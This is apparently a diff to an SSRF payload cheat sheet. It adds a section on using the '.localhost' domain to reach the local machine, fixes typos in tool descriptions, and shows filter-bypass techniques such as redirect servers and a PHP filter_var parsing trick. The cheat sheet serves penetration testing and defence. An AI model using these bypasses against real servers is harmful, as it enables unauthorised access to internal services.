@@ -19,6 +19,7 @@
     * [Bypass Abusing URL Parsing Discrepancy](#bypass-abusing-url-parsing-discrepancy)
     * [Bypass PHP filter_var() Function](#bypass-php-filter_var-function)
     * [Bypass Using JAR Scheme](#bypass-using-jar-scheme)
+    * [Bypass Using TLD localhost](#bypass-using-tld-localhost)
 * [Exploitation via URL Scheme](#exploitation-via-url-scheme)
     * [file://](#file)
     * [http://](#http)
@@ -41,7 +42,7 @@
 * [teknogeek/SSRF-Sheriff](https://github.com/teknogeek/ssrf-sheriff) - Simple SSRF-testing sheriff written in Go
 * [assetnote/surf](https://github.com/assetnote/surf) - Returns a list of viable SSRF candidates
 * [dwisiswant0/ipfuscator](https://github.com/dwisiswant0/ipfuscator) - A blazing-fast, thread-safe, straightforward and zero memory allocations tool to swiftly generate alternative IP(v4) address representations in Go.
-* [Horlad/r3dir](https://github.com/Horlad/r3dir) - a redirection service designed to help bypass SSRF filters that do not validate the redirect location. Intergrated with Burp with help of Hackvertor tags
+* [Horlad/r3dir](https://github.com/Horlad/r3dir) - a redirection service designed to help bypass SSRF filters that do not validate the redirect location. Integrated with Burp with help of Hackvertor tags
 
 ## Methodology
 
@@ -219,7 +220,7 @@ http://127.0.1
 2. Launch the SSRF pointing to `vulnerable.com/index.php?url=http://redirect-server`
 3. You can use response codes [HTTP 307](https://developer.mozilla.org/en-US/docs/Web/HTTP/Status/307) and [HTTP 308](https://developer.mozilla.org/en-US/docs/Web/HTTP/Status/308) in order to retain HTTP method and body after the redirection.
 
-To perform redirects without hosting own redirect server or perform seemless redirect target fuzzing, use [Horlad/r3dir](https://github.com/Horlad/r3dir).
+To perform redirects without hosting own redirect server or perform seamless redirect target fuzzing, use [Horlad/r3dir](https://github.com/Horlad/r3dir).
 
 * Redirects to `http://localhost` with `307 Temporary Redirect` status code
 
@@ -290,6 +291,20 @@ In PHP 7.0.25, `filter_var()` function with the parameter `FILTER_VALIDATE_URL` 
  echo var_dump(filter_var("http://test???test.com", FILTER_VALIDATE_URL));
  echo var_dump(filter_var("0://evil.com;google.com", FILTER_VALIDATE_URL));
 ?>
+```
+
+### Bypass Using TLD localhost
+
+There was a reserved tld called `.localhost`, it can accept arbiratry domains and resolves to the localhost ip, here is an example
+
+```powershell
+$ ping PayloadsAllTheThings.localhost -c 1
+PING PayloadsAllTheThings.localhost (::1) 56 data bytes
+64 bytes from ip6-localhost (::1): icmp_seq=1 ttl=64 time=0.070 ms
+
+--- PayloadsAllTheThings.localhost ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.070/0.070/0.070/0.000 ms
 ```
 
 ### Bypass Using JAR Scheme
